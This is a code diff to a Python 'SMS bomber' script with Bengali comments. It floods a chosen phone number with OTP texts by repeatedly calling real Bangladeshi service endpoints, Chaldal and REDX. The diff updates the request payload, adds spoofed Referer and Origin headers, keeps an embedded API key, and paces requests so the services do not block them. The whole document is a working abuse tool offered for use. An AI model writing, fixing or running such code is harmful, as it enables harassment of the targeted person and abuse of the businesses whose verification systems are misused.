@@ -8,7 +8,7 @@ def clear():
 def main():
     clear()
     print("========================================")
-    print("      BD ULTIMATE SMS BOMBER v4.1       ")
+    print("      BD ULTIMATE SMS BOMBER v4.2       ")
     print("========================================")
     
     target = input("Enter Target Number (01XXXXXXXXX): ")
@@ -19,14 +19,17 @@ def main():
 
     # নাম্বার ফরম্যাট ঠিক করা
     redx_target = "88" + target if not target.startswith("88") else target
+    # চালডালের জন্য নাম্বার ফরম্যাট (উদা: +88019...)
+    chaldal_target = "+88" + target if not target.startswith("+88") else target
 
-    # আপনার ইনস্পেক্ট করা নতুন চালডাল এপিআই কি (API Key)
+    # আপডেট করা এপিআই লিস্ট
     api_list = [
         {
             "name": "Chaldal New",
             "method": "POST",
             "url": "https://chaldal.com/yolk/api-v4/Auth/RequestOtpVerificationWithApiKey?apiKey=0cAFcWeA7DXgfDnqfebh6bRwtZbO6ow2BEUGlFowlgw13RashprLXUz0y7BDEdkpebwpy3lr8TGkMZ_UnyERC74Pi0yu7",
-            "data": {"phoneNumber": target, "otpType": 1}
+            # চালডাল এখন স্ট্রিং আকারে এবং নির্দিষ্ট কি (Key) তে ডাটা নেয়
+            "data": {"phoneNumber": chaldal_target, "otpType": 1, "deviceName": "Android", "deviceToken": ""}
         },
         {
             "name": "REDX",
@@ -37,7 +40,9 @@ def main():
 
     headers = {
         "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Mobile Safari/537.36",
-        "Content-Type": "application/json"
+        "Content-Type": "application/json",
+        "Referer": "https://chaldal.com/",
+        "Origin": "https://chaldal.com"
     }
 
     print(f"\nBombing started on: {target}\n")
@@ -47,11 +52,10 @@ def main():
         for api in api_list:
             if sent >= limit: break
             try:
-                # কানেকশন এরর এড়াতে ভেরিফাই ফলস করা হয়েছে
                 if api["method"] == "POST":
-                    response = requests.post(api["url"], json=api["data"], headers=headers, timeout=15, verify=True)
+                    response = requests.post(api["url"], json=api["data"], headers=headers, timeout=15)
                 else:
-                    response = requests.get(api["url"], headers=headers, timeout=15, verify=True)
+                    response = requests.get(api["url"], headers=headers, timeout=15)
 
                 if response.status_code == 200:
                     sent += 1
@@ -59,14 +63,12 @@ def main():
                 else:
                     print(f"Failed via {api['name']} - Status: {response.status_code}")
             
-            except requests.exceptions.ConnectionError:
-                print(f"Connection Error at {api['name']}: Check your Internet!")
-            except Exception as e:
-                print(f"Error: {e}")
+            except Exception:
+                print(f"Connection Error at {api['name']}. Retrying...")
 
-            time.sleep(4) # ব্লক এড়াতে বিরতি বাড়ানো হয়েছে
+            time.sleep(4) # ৪ সেকেন্ড বিরতি
 
-    print("\n--- Completed ---")
+    print("\n--- Mission Completed ---")
 
 if __name__ == "__main__":
     main()
